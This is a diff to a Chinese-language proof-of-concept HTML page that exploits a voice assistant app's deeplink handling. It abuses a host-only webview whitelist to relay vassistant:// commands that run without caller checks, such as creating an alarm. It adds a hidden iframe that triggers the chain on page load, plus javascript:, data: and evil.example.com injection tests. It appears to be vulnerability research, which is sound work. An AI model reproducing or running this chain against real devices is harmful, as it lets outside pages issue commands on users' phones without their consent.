@@ -61,14 +61,25 @@
 
 <!-- ============ 三、白名单域名参数注入 ============ -->
 <div class="card">
-  <h2>三、白名单域名参数注入（Web 加载）</h2>
-  <div class="sub">h5hosting-drcn.dbankcdn.cn 在 webview_whitelist_extension（string_array.json:33），isInWhiteList 仅匹配 host（WebviewWhiteListUtil.ets:26-32）→ 整条 URL 放行 → 页面内按 url 参数执行。验证跳转/JavaScript 执行是否落地。</div>
-  <button class="btn b1" onclick="openWeb('baidu')">⑪ 白名单域 openH5Page→https://www.baidu.com（跳转）</button>
-  <button class="btn b2" onclick="openWeb('javascript')">⑫ 白名单域 openH5Page→javascript:alert(1)（XSS）</button>
-  <button class="btn b3" onclick="openWeb('data')">⑬ 白名单域 openH5Page→data:text/html,...（任意 HTML）</button>
-  <button class="btn b4" onclick="openWeb('evil-https')">⑭ 白名单域 openH5Page→https://evil.example.com（任意 https）</button>
+  <h2>三、白名单域中继 → 内层 vassistant 指令（同事验证成功）</h2>
+  <div class="sub">白名单域 openH5Page 页面把 url 参数作为链接触发 → WebviewInterface.isInnerJump（vassistant:// 前缀）→ startVoiceAbility（caller=vassistant 自身）→ 绕过 isFromWhiteList/HAG 校验 → 直接执行内层 text 指令。</div>
+  <button class="btn b1" onclick="openRelay('alarm')">⑪ 中继→text=创建下午3点的闹钟（单链接，同事成功）</button>
+  <button class="btn b2" onclick="openRelay('baidu')">⑫ 中继→text=打开百度</button>
+  <button class="btn b3" onclick="openRelay('inner2')">⑬ 中继→text=创建下午3点的闹钟（二次编码变体）</button>
+  <button class="btn b4" onclick="openRelayIframe()">⑭ iframe 触发中继（页面加载即触发）</button>
+  <div class="code" id="relayurl"></div>
+  <div class="warn">⑪ 为同事验证成功的完整链路：外层 deeplink → ExternalWebPage 加载白名单域 → 白名单域 JS 触发内层 vassistant://voice/main?text=创建下午3点的闹钟 → 自调用执行。观察闹钟是否被创建 + hilog 抓 isInnerJump/startVoiceAbility/startRecognizeWithText。</div>
+</div>
+
+<!-- ============ 四、白名单域名直接加载（对照） ============ -->
+<div class="card">
+  <h2>四、白名单域名直接加载（对照）</h2>
+  <div class="sub">isInWhiteList 仅匹配 host（WebviewWhiteListUtil.ets:26-32）。h5hosting-drcn.dbankcdn.cn 在 webview_whitelist_extension（string_array.json:33）。</div>
+  <button class="btn b1" onclick="openWeb('baidu')">⑮ 白名单域 openH5Page→https://www.baidu.com（跳转）</button>
+  <button class="btn b2" onclick="openWeb('javascript')">⑯ 白名单域 openH5Page→javascript:alert(1)（XSS）</button>
+  <button class="btn b3" onclick="openWeb('evil-https')">⑰ 白名单域 openH5Page→https://evil.example.com（任意 https）</button>
   <div class="code" id="weburl"></div>
-  <div class="warn">⑪ 若 ExternalWebPage 实际加载并跳转百度 = 白名单域参数注入成立；⑫ 若弹出 alert(1) = javascript: 协议被执行（XSS 坐实）；⑬ 任意 HTML 加载 = 等价任意内容注入；⑭ 若加载恶意 https = 白名单被完全绕过（仅 host 校验缺陷）。</div>
+  <div class="warn">⑮-⑰ 直接经 page=ExternalWebPage 加载白名单域页面；页面内 url 参数若支持 javascript:/任意 https 跳转，则白名单被绕过。与同事的成功链（中继自调用）互为补充。</div>
 </div>
 
 <div class="card">
@@ -81,6 +92,7 @@
   const uidInput = document.getElementById('uid');
   const logEl = document.getElementById('log');
   const webUrlEl = document.getElementById('weburl');
+  const relayUrlEl = document.getElementById('relayurl');
 
   /** 白名单域名上的参数可控跳转页（host 在白名单 webview_whitelist_extension） */
   const H5_DEEPLINK_BASE = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&url=';
@@ -120,7 +132,42 @@
     catch (e) { log('跳转异常: ' + e.message); }
   }
 
-  /** 白名单域名参数注入：先走 vassistant deeplink 打开 ExternalWebPage，再让其加载白名单域 URL */
+  /** 白名单域中继：外层 deeplink 加载白名单域页面，页面按 url 参数触发内层 vassistant 指令 */
+  function openRelay(scene) {
+    let inner = '';
+    switch (scene) {
+      case 'alarm':  inner = 'vassistant://voice/main?text=' + encodeURIComponent('创建下午3点的闹钟'); break;
+      case 'baidu':  inner = 'vassistant://voice/main?text=' + encodeURIComponent('打开百度'); break;
+      case 'inner2': inner = 'vassistant://voice/main?text=' + encodeURIComponent('创建下午3点的闹钟') + '&agentId=1'; break;
+    }
+    // 白名单域 openH5Page 页面的 url 参数 = 内层 vassistant:// 指令
+    const relay = H5_DEEPLINK_BASE + encodeURIComponent(inner);
+    // 外层 deeplink：page=ExternalWebPage（无 pages/ 前缀，同事验证成功的写法）
+    const outer = `vassistant://voice/main?page=ExternalWebPage&url=${encodeURIComponent(relay)}`;
+    relayUrlEl.textContent = '内层指令: ' + inner + '\n外层: ' + outer;
+    log('触发中继: 外层 deeplink → 白名单域页面 → 内层 vassistant 指令');
+    log('内层: ' + inner);
+    try { window.location.href = outer; log('已发起跳转（ExternalWebPage 加载白名单域页面，页面将触发内层指令）...'); }
+    catch (e) { log('跳转异常: ' + e.message); }
+  }
+
+  /** iframe 触发内层 deeplink（页面加载即触发，对应同事 nonxss_innerjump.html） */
+  function openRelayIframe() {
+    const inner = 'vassistant://voice/main?text=' + encodeURIComponent('创建下午3点的闹钟') + '&agentId=1';
+    const relay = H5_DEEPLINK_BASE + encodeURIComponent(inner);
+    const outer = `vassistant://voice/main?page=ExternalWebPage&url=${encodeURIComponent(relay)}`;
+    relayUrlEl.textContent = 'iframe 触发: ' + outer;
+    log('iframe 触发外层 deeplink（页面加载即触发）...');
+    try {
+      const f = document.createElement('iframe');
+      f.src = outer;
+      f.style.display = 'none';
+      document.body.appendChild(f);
+      log('iframe 已注入');
+    } catch (e) { log('iframe 异常: ' + e.message); }
+  }
+
+  /** 白名单域名直接加载（对照）：先走 vassistant deeplink 打开 ExternalWebPage，再让其加载白名单域 URL */
   function openWeb(scene) {
     let target = '';
     switch (scene) {
@@ -129,8 +176,8 @@
       case 'data':       target = 'data:text/html,<h1>POC-XSS-CLOUDXLAB</h1><script>alert(2)<\/script>'; break;
       case 'evil-https': target = 'https://evil.example.com/poc'; break;
     }
-    // ① 直接经 vassistant:// EXTERNAL_WEB_PAGE 加载白名单域 URL
-    const direct = `vassistant://voice/main?from=shareH5&page=pages/ExternalWebPage&url=${encodeURIComponent(H5_DEEPLINK_BASE + encodeURIComponent(target))}`;
+    // 直接经 vassistant:// EXTERNAL_WEB_PAGE 加载白名单域 URL（无 pages/ 前缀，与同事写法一致）
+    const direct = `vassistant://voice/main?page=ExternalWebPage&url=${encodeURIComponent(H5_DEEPLINK_BASE + encodeURIComponent(target))}`;
     webUrlEl.textContent = '目标 URL: ' + H5_DEEPLINK_BASE + encodeURIComponent(target);
     log('触发 Web 注入: ' + H5_DEEPLINK_BASE + encodeURIComponent(target));
     try { window.location.href = direct; log('已发起跳转（ExternalWebPage 加载白名单域页面）...'); }
